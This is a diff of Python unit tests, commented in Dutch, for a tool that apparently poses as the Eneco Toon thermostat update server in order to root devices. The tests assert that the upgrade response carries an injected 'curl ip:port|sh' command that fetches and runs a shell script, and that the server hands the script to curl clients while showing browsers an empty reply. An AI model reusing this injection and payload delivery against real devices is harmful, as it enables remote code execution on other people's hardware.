@@ -68,12 +68,17 @@ class HttpServersTests(unittest.TestCase):
         self.assertEqual(code, 200)
         self.assertIn("<Status>IN_SUPPLY</Status>", data.decode("utf-8"))
 
-        # 4. GetUpgrade injection
-        upg_xml = '<action class="request" commonname="eneco-001-999" requestid="14"><u:GetUpgrade/></action>'
+        # 4. GetUpgrade injection + firmware versie-logging (incl. waarschuwing bij 5.xx.100)
+        upg_xml = (
+            '<action class="request" uuid="eneco-001-999:hcb_config" commonname="eneco-001-999" requestid="14">'
+            "<u:GetUpgrade><Arch>nxt</Arch><Ver>5.49.100</Ver></u:GetUpgrade></action>"
+        )
         code, _, data = runtime.dispatch_service_center("POST", "/hcb_config", upg_xml, "192.168.99.77")
         self.assertEqual(code, 200)
-        self.assertIn("http://192.168.99.10:8081/payload.sh", data.decode("utf-8"))
+        self.assertIn("7.;curl 192.168.99.10:8081|sh;;", data.decode("utf-8"))
         self.assertTrue(runtime.upgrade_sent)
+        self.assertTrue(any("ver=5.49.100" in line for line in logs))
+        self.assertTrue(any("AWS IoT / testgroep" in line for line in logs))
 
         # 5. Generic Boxtalk action -> CheckFirmwareUpdate
         bt_xml = '<action class="request" commonname="eneco-001-999" requestid="15"><u:Ping/></action>'
@@ -334,9 +339,11 @@ class HttpServersTests(unittest.TestCase):
     def test_service_center_port_also_serves_payload_and_supports_shared_port(self):
         events: list[tuple[str, str]] = []
 
-        def _invoke_handler_get(handler_cls, path: str) -> bytes:
+        def _invoke_handler_get(handler_cls, path: str, user_agent: str = "Mozilla/5.0") -> bytes:
             out = io.BytesIO()
-            req = f"GET {path} HTTP/1.1\r\nHost: 127.0.0.1\r\n\r\n".encode("ascii")
+            req = (
+                f"GET {path} HTTP/1.1\r\nHost: 127.0.0.1\r\nUser-Agent: {user_agent}\r\n\r\n"
+            ).encode("ascii")
 
             class _FakeSocket:
                 def makefile(self, mode: str, *_args, **_kwargs):
@@ -415,6 +422,46 @@ class HttpServersTests(unittest.TestCase):
             raw_sh = _invoke_handler_get(runtime_shared._sc_server.RequestHandlerClass, "/payload.sh").decode("utf-8")
             self.assertIn("200 OK", raw_sh)
             self.assertIn(f"http://127.0.0.1:{free_shared_port}", raw_sh)
+
+            # GET / met curl User-Agent levert ook payload (voor korte injectie `curl ip:poort|sh`), browser krijgt {}
+            raw_curl_root = _invoke_handler_get(
+                runtime_shared._sc_server.RequestHandlerClass, "/", user_agent="curl/7.50.0"
+            ).decode("utf-8")
+            self.assertIn("200 OK", raw_curl_root)
+            self.assertIn("#!/bin/sh", raw_curl_root)
+
+            raw_browser_root = _invoke_handler_get(
+                runtime_shared._sc_server.RequestHandlerClass, "/", user_agent="Mozilla/5.0"
+            ).decode("utf-8")
+            self.assertIn("200 OK", raw_browser_root)
+            self.assertTrue(raw_browser_root.endswith("{}"))
+
+            # Chunked POST body op Service Center wordt correct geparst
+            xml_body = (
+                b'<action class="invoke" commonname="toon-chunk" requestid="88">'
+                b"<u:GetUpgrade><Arch>nxt</Arch><Ver>4.9.25</Ver></u:GetUpgrade></action>"
+            )
+            chunked_payload = f"{len(xml_body):x}\r\n".encode("ascii") + xml_body + b"\r\n0\r\n\r\n"
+            post_out = io.BytesIO()
+            post_req = (
+                b"POST /hcb_config HTTP/1.1\r\nHost: 127.0.0.1\r\n"
+                b"Transfer-Encoding: chunked\r\n\r\n" + chunked_payload
+            )
+
+            class _ChunkedSocket:
+                def makefile(self, mode: str, *_args, **_kwargs):
+                    return io.BytesIO(post_req) if "r" in mode else post_out
+
+                def settimeout(self, _t):
+                    pass
+
+                def sendall(self, data: bytes):
+                    post_out.write(data)
+
+            runtime_shared._sc_server.RequestHandlerClass(_ChunkedSocket(), ("192.168.99.77", 54322), None)
+            chunk_resp = post_out.getvalue().decode("utf-8")
+            self.assertIn("200 OK", chunk_resp)
+            self.assertIn(f"7.;curl 127.0.0.1:{free_shared_port}|sh;;", chunk_resp)
         finally:
             runtime_shared.stop()
         self.assertFalse(runtime_shared.is_running)
